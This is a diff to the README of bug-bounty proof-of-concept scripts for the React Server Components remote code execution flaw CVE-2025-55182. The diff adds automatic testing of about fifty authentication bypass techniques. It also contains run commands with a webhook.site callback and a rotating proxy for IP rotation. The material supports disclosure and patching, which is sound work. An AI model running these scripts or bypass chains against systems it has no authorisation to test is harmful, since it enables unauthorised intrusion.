@@ -146,7 +146,8 @@ python3 math_poc.py -u https://target.com --proxy "$PROXY" -o math_evidence.json
 - Sends payload that attempts to execute calculation on server
 - Checks response for calculation result (proves code execution)
 - Optionally sends result to callback URL (double verification)
-- Saves full metadata for evidence
+- **Automatically tests ~50 auth bypass techniques on 401/403 responses**
+- Saves full metadata for evidence (including bypass test results)
 
 **Why this is safe:**
 - Only performs arithmetic (no system commands)
@@ -187,10 +188,18 @@ python3 math_poc.py \
 ```
 
 **What to look for:**
+
+**If endpoint is public (HTTP 200):**
 1. **In response:** Calculation result (e.g., "8" from "5 + 3")
 2. **In webhook.site:** Incoming request from the server
+3. If both appear, you have definitive proof of code execution.
 
-If both appear, you have definitive proof of code execution.
+**If endpoint requires auth (HTTP 401/403):**
+1. Script automatically runs ~50 auth bypass tests
+2. Look for `[✓] POTENTIAL BYPASS!` messages in output
+3. Check `math_evidence.json` → `auth_bypass_tests` → `successful_bypasses`
+4. If bypass found: Re-run with the successful bypass technique + callback to verify full chain
+5. **Bug chain:** Auth Bypass → RCE (CVE-2025-55182) - report both vulnerabilities
 
 ### Step 4: Collect Evidence
 
@@ -219,9 +228,9 @@ All POC scripts automatically capture and include in evidence:
 
 ---
 
-## v2.17 Features (Matching Scanner Style)
+## v2.18 Features (Matching Scanner Style)
 
-Both POC scripts now include all the features from the v2.17 scanner:
+Both POC scripts include all the features from the v2.17 scanner, plus:
 
 | Feature | Description |
 |---------|-------------|
@@ -232,6 +241,7 @@ Both POC scripts now include all the features from the v2.17 scanner:
 | **Timeout Control** | `--timeout` flag for slow connections |
 | **CA Cert Support** | `--ca-cert` for internal/corporate sites |
 | **Credential Masking** | Safe logging with `****:****` |
+| **Auth Bypass Testing** | Auto-tests ~50 bypass techniques on 401/403 (math_poc.py only) |
 
 ---
 
@@ -256,7 +266,7 @@ Options:
 
 ```
 usage: math_poc.py [-h] -u URL [-e ENDPOINT] [--proxy PROXY] [--callback CALLBACK]
-                   [-o OUTPUT] [--timeout TIMEOUT] [--ca-cert CA_CERT]
+                   [-o OUTPUT] [--timeout TIMEOUT] [--ca-cert CA_CERT] [--no-auth-bypass]
 
 Options:
   -u, --url URL          Target URL (required)
@@ -266,6 +276,7 @@ Options:
   -o, --output OUTPUT    Save results to JSON
   --timeout TIMEOUT      Request timeout seconds (default: 15)
   --ca-cert CA_CERT      CA certificate bundle for internal sites
+  --no-auth-bypass        Disable automatic auth bypass testing (default: enabled)
 ```
 
 ---
@@ -374,9 +385,14 @@ Auth Bypass + Remote Code Execution Chain via CVE-2025-55182
 The target application uses React Server Components vulnerable to CVE-2025-55182,
 allowing unauthenticated remote code execution. CVSS: 10.0 (Critical).
 
+[If auth bypass found, add:]
+Additionally, the RSC endpoint is protected by authentication, but an authentication
+bypass was discovered that allows unauthenticated access. This creates a critical chain:
+Auth Bypass → RCE (CVE-2025-55182).
+
 Evidence attached:
 - validation_evidence.json
-- math_evidence.json (includes auth bypass test results)
+- math_evidence.json (includes auth bypass test results if applicable)
 - callback_screenshot.png (if applicable)
 ```
 
@@ -385,21 +401,68 @@ Evidence attached:
 - **Priority:** P0 (Active exploitation by Chinese APT groups since Dec 3, 2025)
 
 **Steps to Reproduce:**
-```bash
-python3 safe_poc_validator.py -u https://target.com -o validation_evidence.json
 
-# 2. Run math POC (optional)
-python3 math_poc.py -u https://target.com --callback https://webhook.site/ID -o math_evidence.json
-```
+1. **Prerequisites:**
+   ```bash
+   # Set proxy (if needed for IP rotation)
+   export PROXY="http://username:password@p.webshare.io:80"
+   
+   # Get callback URL (optional but recommended)
+   # Visit https://webhook.site and copy your unique URL
+   ```
+
+2. **Validate vulnerability:**
+   ```bash
+   python3 safe_poc_validator.py -u https://target.com -o validation_evidence.json
+   ```
+   **Expected:** `[CRITICAL] VULNERABILITY CONFIRMED` with Flight protocol markers
+
+3. **Prove code execution:**
+   ```bash
+   python3 math_poc.py -u https://target.com --callback https://webhook.site/YOUR-ID -o math_evidence.json
+   ```
+   **Expected:** 
+   - If endpoint is public: HTTP 200 with calculation result OR callback received
+   - If endpoint requires auth (401/403): Script automatically tests ~50 auth bypass techniques
+     - If bypass found: HTTP 200 response using bypass technique
+     - Check `math_evidence.json` for `auth_bypass_tests` section with successful bypasses
+
+4. **Verify callback (if used):**
+   - Check webhook.site page for incoming request from target server
+   - Screenshot the callback request as evidence
+
+**Note:** If auth bypass is found, the vulnerability chain is: **Auth Bypass → RCE (CVE-2025-55182)**
 
 **Recommended Fix:**
+
+**If NO auth bypass found (endpoint is public):**
 ```bash
 # Upgrade React
 npm install react@19.0.1 react-dom@19.0.1
+# Or use 19.1.2, 19.2.1+
 
 # Upgrade Next.js (if applicable)
 npm install next@15.0.5
+# Or use 15.1.9, 15.2.6, 15.3.6, 15.4.8, 15.5.7, 16.0.7
 ```
+
+**If auth bypass IS found (endpoint requires authentication):**
+```bash
+# 1. Fix authentication/authorization bypass vulnerability
+#    - Review and fix the bypass technique(s) identified in math_evidence.json
+#    - Common fixes: Proper path normalization, header validation, method restrictions
+#    - Ensure authentication checks cannot be bypassed via path manipulation or headers
+
+# 2. Upgrade React (still required)
+npm install react@19.0.1 react-dom@19.0.1
+# Or use 19.1.2, 19.2.1+
+
+# 3. Upgrade Next.js (if applicable)
+npm install next@15.0.5
+# Or use 15.1.9, 15.2.6, 15.3.6, 15.4.8, 15.5.7, 16.0.7
+```
+
+**Important:** Both vulnerabilities must be fixed. The auth bypass allows unauthenticated access, and the React RCE allows code execution once access is gained.
 
 ---
 
